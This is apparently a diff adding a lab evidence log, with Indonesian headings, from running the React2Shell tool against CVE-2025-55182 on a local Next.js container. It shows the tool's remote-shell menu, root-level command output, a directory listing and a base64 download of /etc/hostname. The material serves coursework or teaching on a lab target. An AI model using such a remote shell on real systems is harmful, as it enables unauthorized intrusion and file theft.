@@ -1,0 +1,49 @@
+===================================================================
+ HASIL UJI React2Shell / CVE-2025-55182 - 2026-12-01T16:55:32Z
+ Target: http://127.0.0.1:3005/
+ Tool  : https://github.com/xalgord/React2Shell
+===================================================================
+╔════════════════════════════════════════════════════════════╗
+║              React2Shell - Next.js RCE Shell               ║
+║  Target: http://127.0.0.1:3005/                            ║
+║  Root Mode: OFF                                            ║
+║  Type: Standalone (No Dependencies)                        ║
+╚════════════════════════════════════════════════════════════╝
+
+Commands:
+  .root     - Toggle root mode (sudo -i)
+  .save     - Save output to file
+  .download - Download file from target
+  .exit     - Exit shell
+  .help     - Show this help
+
+[*] Initializing shell...
+ubuntu@target:/app$ uid=0(root) gid=0(root) groups=0(root),0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)
+ubuntu@target:/app$ root
+ubuntu@target:/app$ /app
+ubuntu@target:/app$ Linux ba7ce27e226f 6.8.0-146-generic #146-Ubuntu SMP PREEMPT_DYNAMIC Thu Sep  3 16:12:30 UTC 2026 x86_64 Linux
+ubuntu@target:/app$ NAME="Alpine Linux"
+ID=alpine
+VERSION_ID=3.24.2
+ubuntu@target:/app$ total 32
+drwxr-xr-x    5 root     root          4096 Dec  1 16:55 .
+drwxr-xr-x    1 root     root          4096 Dec  1 16:55 ..
+drwxr-xr-x    6 root     root          4096 Dec  1 16:55 .next
+-rw-r--r--    1 root     root           308 Dec  1 16:15 Dockerfile
+drwxr-xr-x    2 root     root          4096 Dec  1 16:14 app
+-rw-r--r--    1 root     root           119 Dec  1 16:14 next.config.mjs
+drwxr-xr-x   22 root     root          4096 Dec  1 16:55 node_modules
+-rw-r--r--    1 root     root           277 Dec  1 16:14 package.json
+ubuntu@target:/app$ [*] Downloading /etc/hostname (via base64)...
+[+] Downloaded to: /home/kuliah/ngajar/offensive-cheatsheet/tugas-9/react2shell/evidence/downloaded/hostname.txt
+[+] Size: 13 bytes
+ubuntu@target:/app$ 
+[+] Shell session ended
+
+===================================================================
+ File hasil download (.download):
+ba7ce27e226f
+
+ Catatan: container berjalan sebagai root, jadi '.root' (sudo -i)
+          tidak diperlukan untuk menunjukkan eskalasi di lab ini.
+===================================================================
